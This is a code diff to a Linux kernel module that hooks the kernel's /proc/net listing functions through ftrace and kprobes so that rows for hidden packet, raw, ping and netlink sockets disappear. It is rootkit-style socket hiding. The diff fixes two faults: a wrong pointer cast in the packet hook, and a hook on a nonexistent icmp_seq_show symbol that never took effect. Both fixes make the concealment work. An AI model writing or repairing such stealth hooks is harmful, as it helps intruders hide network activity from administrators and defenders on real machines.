@@ -1050,7 +1050,14 @@ static notrace bool packet_sock_hidden(struct sock *sk)
 static notrace asmlinkage long hooked_packet_seq_show(struct seq_file *seq,
                                                       void *v)
 {
-    struct sock *sk = v;
+    /* af_packet's seq walk hands .show an &sk->sk_node hlist node, not the
+     * sock itself (packet_seq_show does sk_entry(v)). Treating v as a sock
+     * read garbage sk_socket and the row leaked (matrix hosted@9090639
+     * cell 2: HIDROW ffff... 14447). Derive the sock like the kernel does. */
+    struct sock *sk = (v == SEQ_START_TOKEN)
+                          ? NULL
+                          : hlist_entry((struct hlist_node *)v, struct sock,
+                                        sk_node);
 
     if (v == SEQ_START_TOKEN || !sk || (unsigned long)sk < PAGE_SIZE) {
         /* The inode table is a snapshot taken when a process hid itself;
@@ -1129,8 +1136,13 @@ static struct ftrace_hook hooks[] = {
     HOOK("packet_seq_show", hooked_packet_seq_show, &orig_packet_seq_show),
     /* KP-P2: SOCK_RAW rows vanish from /proc/net/raw (one cb for v4+v6). */
     HOOK("raw_seq_show", hooked_raw_seq_show, &orig_raw_seq_show),
-    /* KP-P3: ping-socket rows vanish from /proc/net/icmp. */
-    HOOK("icmp_seq_show", hooked_icmp_seq_show, &orig_icmp_seq_show),
+    /* KP-P3: ping-socket rows vanish from /proc/net/icmp{,6}. The show
+     * callbacks are ping_v4_seq_show / ping_v6_seq_show — no symbol named
+     * icmp_seq_show exists on any supported kernel (resolve failed -ENOENT
+     * on 6.8, matrix hosted@9090639), so the old entry silently never
+     * armed and C34 was vacuous wherever ping sockets were creatable. */
+    HOOK("ping_v4_seq_show", hooked_icmp_seq_show, &orig_icmp_seq_show),
+    HOOK("ping_v6_seq_show", hooked_icmp_seq_show, &orig_icmp_seq_show),
     /* KP-P4: netlink-socket rows vanish from /proc/net/netlink. */
     HOOK("netlink_seq_show", hooked_netlink_seq_show,
          &orig_netlink_seq_show),
@@ -1291,16 +1303,19 @@ static int hook_unix_seq_show_kp(struct pt_regs *regs)
     return unix_sock_is_hidden(sk) ? NCH_HIDE_ZERO : 0;
 }
 /* KP-P1 kprobe backend: packet_seq_show(seq, v) — v in dx. Skip the
- * original for a hidden-socket inode so the row is never rendered. */
+ * original for a hidden-socket inode so the row is never rendered.
+ * Same hlist_node-vs-sock distinction as the ftrace variant: af_packet
+ * passes &sk->sk_node, so derive the sock with hlist_entry first. */
 static int hook_packet_seq_show_kp(struct pt_regs *regs)
 {
     void *v = (void *)regs->dx;
-    struct sock *sk = v;
 
     if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
         (unsigned long)v < PAGE_SIZE)
         return 0;
-    return packet_sock_hidden(sk) ? NCH_HIDE_ZERO : 0;
+    return packet_sock_hidden(hlist_entry((struct hlist_node *)v,
+                                          struct sock, sk_node))
+        ? NCH_HIDE_ZERO : 0;
 }
 static int hook_raw_seq_show_kp(struct pt_regs *regs)
 {
@@ -1312,7 +1327,8 @@ static int hook_raw_seq_show_kp(struct pt_regs *regs)
         return 0;
     return packet_sock_hidden(sk) ? NCH_HIDE_ZERO : 0;
 }
-/* KP-P3 kprobe backend: icmp_seq_show(seq, v) — v in dx. */
+/* KP-P3 kprobe backend: ping_v4/v6_seq_show(seq, v) — v in dx, a struct
+ * sock * (ping_get_idx/ping_get_next return the sock directly). */
 static int hook_icmp_seq_show_kp(struct pt_regs *regs)
 {
     void *v = (void *)regs->dx;
@@ -1512,7 +1528,8 @@ static struct ftrace_hook hooks[] = {
     HOOK("unix_seq_show", hook_unix_seq_show_kp, NULL),
     HOOK("packet_seq_show", hook_packet_seq_show_kp, NULL),
     HOOK("raw_seq_show", hook_raw_seq_show_kp, NULL),
-    HOOK("icmp_seq_show", hook_icmp_seq_show_kp, NULL),
+    HOOK("ping_v4_seq_show", hook_icmp_seq_show_kp, NULL),
+    HOOK("ping_v6_seq_show", hook_icmp_seq_show_kp, NULL),
     HOOK("netlink_seq_show", hook_netlink_seq_show_kp, NULL),
     HOOK("sys_bind", hook_inet_bind_kp, NULL),
     HOOK("tpacket_rcv", hook_tpacket_rcv_kp, NULL),
